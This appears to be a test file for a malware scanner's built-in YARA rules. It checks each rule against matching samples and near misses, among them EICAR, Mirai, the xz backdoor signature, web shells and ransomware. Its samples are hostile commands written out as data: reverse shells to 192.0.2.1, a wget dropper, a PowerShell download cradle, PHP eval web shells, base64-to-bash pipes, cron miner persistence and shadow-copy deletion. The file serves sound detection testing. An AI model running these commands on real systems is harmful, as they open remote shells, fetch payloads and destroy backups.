@@ -1,0 +1,355 @@
+# Built-in rules — rules.cyr surface
+#
+# Each rule has text it must match and a near miss it must not. Every sample goes
+# through the whole built-in set, and a match must be the only one.
+
+include "src/lib.cyr"
+
+# The EICAR test file, in two halves so that this source does not contain it.
+fn eicar() {
+    return str_cat(str_from("X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR"),
+      str_from("-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"));
+}
+
+fn rule_hits(sample) {
+    return yara_engine_scan(get_yara_engine(), str_data(sample), str_len(sample));
+}
+
+# `sample` (a Str) matches `rule` and no other.
+fn fires(rule, sample, msg) {
+    var hits = rule_hits(sample);
+    var ok = 0;
+    if (vec_len(hits) == 1) {
+        if (str_eq(load64(vec_get(hits, 0)), str_from(rule))) { ok = 1; }
+    }
+    if (ok == 0) {
+        for (var i = 0; i < vec_len(hits); i = i + 1) {
+            str_println(str_cat(str_from("    matched: "), load64(vec_get(hits, i))));
+        }
+    }
+    assert(ok, msg);
+    return 0;
+}
+
+# `sample` (a Str) matches nothing.
+fn quiet(sample, msg) {
+    var hits = rule_hits(sample);
+    for (var i = 0; i < vec_len(hits); i = i + 1) {
+        str_println(str_cat(str_from("    matched: "), load64(vec_get(hits, i))));
+    }
+    assert_eq(vec_len(hits), 0, msg);
+    return 0;
+}
+
+# A 64-bit little-endian ELF file of type `etype` (2 program, 3 library) holding `body`.
+fn elf_with(etype, body) {
+    var n = 128 + str_len(body);
+    var d = alloc(n);
+    memset(d, 0, n);
+    store32(d, 0x464C457F);
+    store8(d + 4, 2);
+    store8(d + 5, 1);
+    store8(d + 6, 1);
+    store8(d + 16, etype);
+    store8(d + 18, 62);
+    store8(d + 20, 1);
+    store8(d + 52, 64);
+    memcpy(d + 128, str_data(body), str_len(body));
+    return str_new(d, n);
+}
+
+# A 64-bit Windows program holding `body`.
+fn pe_with(body) {
+    var n = 512 + str_len(body);
+    var d = alloc(n);
+    memset(d, 0, n);
+    store16(d, 0x5A4D);
+    store32(d + 0x3C, 0x80);
+    store32(d + 0x80, 0x4550);
+    store16(d + 0x84, 0x8664);
+    store16(d + 0x94, 0xF0);
+    store16(d + 0x98, 0x20B);
+    memcpy(d + 512, str_data(body), str_len(body));
+    return str_new(d, n);
+}
+
+fn repeated(ch, n) {
+    var d = alloc(n);
+    memset(d, ch, n);
+    return str_new(d, n);
+}
+
+fn xor22(text) {
+    var n = strlen(text);
+    var d = alloc(n);
+    for (var i = 0; i < n; i = i + 1) { store8(d + i, load8(text + i) ^ 0x22); }
+    return str_new(d, n);
+}
+
+fn utf16(text) {
+    var n = strlen(text);
+    var d = alloc(n * 2);
+    for (var i = 0; i < n; i = i + 1) {
+        store8(d + i * 2, load8(text + i));
+        store8(d + i * 2 + 1, 0);
+    }
+    return str_new(d, n * 2);
+}
+
+# ----------------------------------------------------------------
+# EICAR: the first 68 bytes, then only whitespace, 128 bytes at most
+# (eicar.org/download-anti-malware-testfile)
+# ----------------------------------------------------------------
+
+fn test_eicar() {
+    test_group("eicar");
+    var e = eicar();
+    assert_eq(str_len(e), 68, "the test string is 68 bytes");
+    fires("EicarTestFile", e, "the file as published");
+
+    fires("EicarTestFile", str_cat(e, str_from("\n")), "ended by LF");
+    fires("EicarTestFile", str_cat(e, str_from("\r\n")), "ended by CR LF");
+    fires("EicarTestFile", str_cat(e, str_from(" \t")), "ended by a space and a tab");
+    fires("EicarTestFile", str_cat(e, repeated(26, 1)), "ended by Ctrl-Z");
+    fires("EicarTestFile", str_cat(e, repeated(32, 60)), "128 bytes with the whitespace");
+
+    quiet(str_cat(e, repeated(32, 61)), "129 bytes is not the test file");
+    quiet(str_cat(e, str_from("x")), "nor is one followed by text");
+    quiet(str_cat(e, str_from("\n\nx")), "nor by text after whitespace");
+    quiet(str_cat(e, repeated(0, 1)), "nor by a zero byte");
+    quiet(str_cat(e, repeated(11, 1)), "nor by a vertical tab, which the definition leaves out");
+    quiet(str_cat(str_from(" "), e), "nor one that starts with a space");
+    quiet(str_cat(str_from("see: "), e), "nor a text that quotes it");
+    quiet(str_substr(e, 0, 67), "nor the first 67 bytes");
+    quiet(str_lower(e), "nor the string in lower case");
+
+    # "The third character is the capital letter O, not the digit zero."
+    var zero = str_cat(e, str_from(""));
+    store8(str_data(zero) + 2, 48);
+    quiet(zero, "nor the string with a zero for the letter O");
+    return 0;
+}
+
+# The same file as a whole scan sees it: once, Critical, also inside archives.
+fn test_eicar_findings() {
+    test_group("eicar_findings");
+    var e = eicar();
+    var target = scan_target_memory();
+    assert_eq(vec_len(analyze_findings(str_data(e), 68, target)), 0, "nothing else is said about it");
+    var out = vec_new();
+    yara_scan_into(out, target, get_yara_engine(), str_data(e), 68);
+    assert_eq(vec_len(out), 1, "one finding");
+    if (vec_len(out) == 1) { assert_eq(load64(vec_get(out, 0) + 16), SEVERITY_CRITICAL, "Critical"); }
+
+    # eicar_com.zip as eicar.org serves it: one stored entry, 184 bytes.
+    var zip = alloc(184);
+    memset(zip, 0, 184);
+    store32(zip, 0x04034B50);
+    store32(zip + 18, 68);
+    store32(zip + 22, 68);
+    store8(zip + 26, 9);
+    memcpy(zip + 30, "eicar.com", 9);
+    memcpy(zip + 39, str_data(e), 68);
+    store32(zip + 107, 0x02014B50);
+    store32(zip + 127, 68);
+    store32(zip + 131, 68);
+    store8(zip + 135, 9);
+    memcpy(zip + 153, "eicar.com", 9);
+    store32(zip + 162, 0x06054B50);
+    store8(zip + 170, 1);
+    store8(zip + 172, 1);
+    store8(zip + 174, 55);
+    store8(zip + 178, 107);
+    var inside = vec_new();
+    archive_scan_into(inside, zip, 184, 0, ARCHIVE_MAX_DEPTH);
+    assert_eq(vec_len(inside), 1, "found in a ZIP, with nothing left unscanned");
+    if (vec_len(inside) == 1) {
+        assert(str_eq(load64(vec_get(inside, 0) + 24), str_from("EicarTestFile")), "by name");
+    }
+    return 0;
+}
+
+# ----------------------------------------------------------------
+# Linux programs
+# ----------------------------------------------------------------
+
+fn test_linux_programs() {
+    test_group("linux_programs");
+
+    var two = str_cat(xor22("/bin/busybox MIRAI"), xor22("zollard"));
+    fires("MiraiBot", elf_with(2, two), "two Mirai strings in an ELF program");
+    quiet(elf_with(2, xor22("zollard")), "one is not enough");
+    quiet(elf_with(2, str_from("zollard /bin/busybox nameserver")), "the plain words are not encoded");
+    quiet(two, "and outside a program they are only bytes");
+
+    var sig = alloc(8);
+    var code = parse_hex_pattern(str_from("f30f1efa554889f54c89ce5389fb81e7000000804883ec28488954241848894c2410"), sig);
+    var xz = str_new(code, load64(sig));
+    assert_eq(str_len(xz), 34, "the xz signature is 34 bytes");
+    fires("XzBackdoor", elf_with(3, xz), "the xz backdoor's code in a library");
+    quiet(elf_with(3, str_substr(xz, 0, 33)), "its first 33 bytes are not a match");
+    quiet(xz, "nor is the signature in a file that is not a program");
+
+    var hook = str_from("readdir dlsym /etc/ld.so.preload");
+    fires("PreloadRootkit", elf_with(3, hook), "a library that hides itself");
+    quiet(elf_with(2, hook), "a program is not preloaded");
+    quiet(elf_with(3, str_from("readdir dlsym")), "a library that never names the preload file");
+    quiet(elf_with(3, str_cat(hook, repeated(65, 2 * 1024 * 1024))), "nor one as large as the Java runtime");
+
+    fires("CoinMiner", elf_with(2, str_from("stratum+tcp://pool mining.subscribe")), "a Stratum miner");
+    quiet(elf_with(2, str_from("a data mining.subscribe button")), "one of its words alone");
+
+    var linux_upx = str_from("UPX! $Info: This file is packed with the UPX executable packer http://upx.sf.net $");
+    fires("UPXPacked", elf_with(2, linux_upx), "what UPX leaves in a Linux program");
+    fires("UPXPacked", pe_with(str_from("UPX0 UPX1 UPX!")), "and in a Windows program");
+    quiet(elf_with(2, str_from("UPX0 UPX1 UPX!")), "a program that only knows the section names");
+    quiet(linux_upx, "a text about UPX");
+    return 0;
+}
+
+# ----------------------------------------------------------------
+# Scripts and commands
+# ----------------------------------------------------------------
+
+fn test_reverse_shell() {
+    test_group("reverse_shell");
+    var r = "ReverseShell";
+    fires(r, str_from("bash -i >& /dev/tcp/192.0.2.1/4444 0>&1"), "bash");
+    fires(r, str_from("rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.0.2.1 1 >/tmp/f"), "a named pipe");
+    fires(r, str_from("nc -e /bin/sh 192.0.2.1 4444"), "nc -e");
+    fires(r, str_from("ncat -e /bin/bash 192.0.2.1 4444"), "ncat -e");
+    var py = "s=socket.socket();s.connect((\"192.0.2.1\",1234));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1)";
+    fires(r, str_from(py), "Python");
+    fires(r, str_from("open(STDIN,\">&S\");exec(\"/bin/sh -i\");"), "Perl and PHP");
+    fires(r, elf_with(2, str_from("bash -i >& /dev/tcp/192.0.2.1/4444 0>&1")), "and inside a program");
+
+    quiet(str_from("rsync -e /bin/ssh src host:dst"), "rsync over ssh contains `nc -e /bin/s`");
+    quiet(str_from("exec 3<>/dev/tcp/localhost/80; echo > /dev/null 0>&1"), "a port check through /dev/tcp");
+    quiet(str_from("mkfifo /tmp/queue; make 2>&1 | tee log"), "a named pipe and no shell");
+    quiet(str_from("s.connect((host, port)); data = s.recv(10)"), "a Python client");
+    quiet(str_from("os.dup2(log.fileno(), 1)"), "a Python daemon");
+    return 0;
+}
+
+fn test_scripts() {
+    test_group("scripts");
+    var bot = str_from("cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; wget http://192.0.2.1/a");
+    fires("IoTDropperScript", bot, "a Mirai installer");
+    quiet(str_from("cd /tmp || exit 1\ncd /var/run"), "a script that changes directory");
+
+    fires("CryptojackingScript", str_from("pkill -f kdevtmpfsi; echo SELINUX=disabled >/etc/selinux/config"),
+      "a miner's installer");
+    fires("CryptojackingScript", str_from("(crontab -l; echo '* * * * * /tmp/xmrig') | crontab -"), "one that stays");
+    quiet(str_from("./xmrig --help"), "a miner that changes nothing");
+    quiet(str_from("crontab -l; setenforce 0; pkill -f myserver"), "administration without a miner");
+
+    fires("WebShell", str_from("<?php @eval($_POST['password']);?>"), "China Chopper, PHP");
+    fires("WebShell", str_from("<%@ Page Language=\"Jscript\"%><%eval(Request.Item[\"password\"],\"unsafe\");%>"),
+      "China Chopper, ASPX");
+    fires("WebShell", str_from("<?php system($_GET['cmd']); ?>"), "a command page");
+    fires("WebShell", str_from("<?php eval(base64_decode('aGk=')); ?>"), "a hidden page");
+    quiet(str_from("<?php $name = htmlspecialchars($_POST['name']); curl_exec($ch); ?>"), "a form");
+
+    fires("EncodedScriptPayload", str_from("if name == 'nt': exec(b64decode('CmltcG9ydCB'))"), "Python, hidden");
+    fires("EncodedScriptPayload", str_from("__import__('base64').b64decode(\"Zn\")"), "Python, more hidden");
+    fires("EncodedScriptPayload", str_from("echo aGk= | base64 -d | bash"), "shell");
+    fires("EncodedScriptPayload", str_from("echo aGk= | base64 -d | sh\n"), "shell, to sh");
+    quiet(str_from("echo aGk= | base64 -d | sha256sum"), "a checksum contains `base64 -d | sh`");
+    quiet(str_from("data = base64.b64decode(text); cursor.execute(sql)"), "decoding without running");
+
+    fires("PowerShellDownload", str_from("IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.1/a')"),
+      "a PowerShell cradle");
+    fires("PowerShellDownload", str_from("invoke-expression ((new-object net.webclient).downloadstring('x'))"),
+      "in any case");
+    quiet(str_from("$page = (New-Object Net.WebClient).DownloadString('http://192.0.2.1/a')"), "a download, not run");
+    return 0;
+}
+
+# ----------------------------------------------------------------
+# Windows programs, ransomware, shellcode
+# ----------------------------------------------------------------
+
+fn test_windows_programs() {
+    test_group("windows_programs");
+    var apis = str_from("VirtualAllocEx WriteProcessMemory");
+    fires("SuspiciousAPIs", pe_with(apis), "a program that writes into others");
+    fires("SuspiciousAPIs", str_cat(str_from("[DllImport(\"kernel32.dll\")] "), apis), "a .NET script that does");
+    quiet(pe_with(str_from("VirtualAllocEx")), "one of the functions");
+    quiet(pe_with(str_from("DllImport VirtualAllocEx")), "one of them from .NET");
+    quiet(apis, "a list of functions");
+    quiet(elf_with(2, apis), "a Linux program that names them");
+
+    fires("ReflectiveLoader", pe_with(str_from("_ReflectiveLoader@4")), "a library that loads itself");
+    quiet(str_from("ReflectiveLoader"), "its name in a text");
+
+    fires("Mimikatz", str_from("privilege::debug sekurlsa::logonpasswords"), "mimikatz commands");
+    fires("Mimikatz", pe_with(str_cat(utf16("sekurlsa"), utf16("logonpasswords"))), "mimikatz itself, in UTF-16");
+    quiet(str_from("privilege::debug"), "one command");
+
+    var r = "RecoveryDeletion";
+    fires(r, str_from("vssadmin.exe Delete Shadows /all /quiet"), "deleting shadow copies");
+    fires(r, str_from("wmic SHADOWCOPY DELETE"), "with wmic");
+    fires(r, pe_with(utf16("wbadmin delete catalog -quiet")), "the backup catalog, in UTF-16");
+    var bcd = str_from("bcdedit /set {default} bootstatuspolicy ignoreallfailures & ");
+    fires(r, str_cat(bcd, str_from("bcdedit /set {default} recoveryenabled no")), "turning recovery off");
+    quiet(str_from("bcdedit /set {default} recoveryenabled no"), "one setting of the two");
+    quiet(str_from("vssadmin list shadows"), "listing shadow copies");
+    return 0;
+}
+
+fn test_ransom_note() {
+    test_group("ransom_note");
+    var r = "RansomwareIndicators";
+    fires(r, str_from("Ooops, your files have been encrypted! Send $300 worth of bitcoin to this address"), "WannaCry");
+    fires(r, str_from("all your essential files were encrypted. Contact us through TOR browser"), "BlackSuit");
+    fires(r, str_from("Your data is stolen and encrypted. http://example.onion/"), "LockBit");
+    quiet(str_from("bitcoin wallets decrypt with a passphrase"), "bitcoin and decrypt, which 1.3.5 called a note");
+    quiet(str_from("Backup files are encrypted with your key."), "a backup program");
+    return 0;
+}
+
+fn test_nop_sled() {
+    test_group("nop_sled");
+    var sled = repeated(0x90, 32);
+    fires("NopSled", str_cat(str_from("data "), sled), "32 NOPs in a data file");
+    quiet(str_cat(str_from("data "), repeated(0x90, 31)), "31");
+    quiet(elf_with(2, sled), "padding in a Linux program");
+    quiet(pe_with(sled), "in a Windows program");
+    quiet(str_cat(str_from("!<arch>\n"), sled), "and in a static library");
+    return 0;
+}
+
+# The type of a file is not a finding (ADR 0003).
+fn test_ordinary_files() {
+    test_group("ordinary_files");
+    quiet(elf_with(2, str_from("usage: ls [OPTION]... [FILE]...")), "a Linux program");
+    quiet(pe_with(str_from("This program cannot be run in DOS mode")), "a Windows program");
+    quiet(str_from("#!/bin/sh\necho hello\n"), "a script");
+    quiet(str_from(""), "an empty file");
+    var engine = get_yara_engine();
+    for (var i = 0; i < yara_engine_rule_count(engine); i = i + 1) {
+        var rule = vec_get(load64(engine), i);
+        assert(str_len(load64(rule + 8)) > 0, "every rule says what it found");
+        assert(load64(rule + 16) > SEVERITY_INFO, "and is worth reporting");
+    }
+    return 0;
+}
+
+fn main() {
+    phylax_init();
+
+    test_eicar();
+    test_eicar_findings();
+    test_linux_programs();
+    test_reverse_shell();
+    test_scripts();
+    test_windows_programs();
+    test_ransom_note();
+    test_nop_sled();
+    test_ordinary_files();
+
+    return assert_summary();
+}
+
+var exit_code = main();
+sys_exit(exit_code);
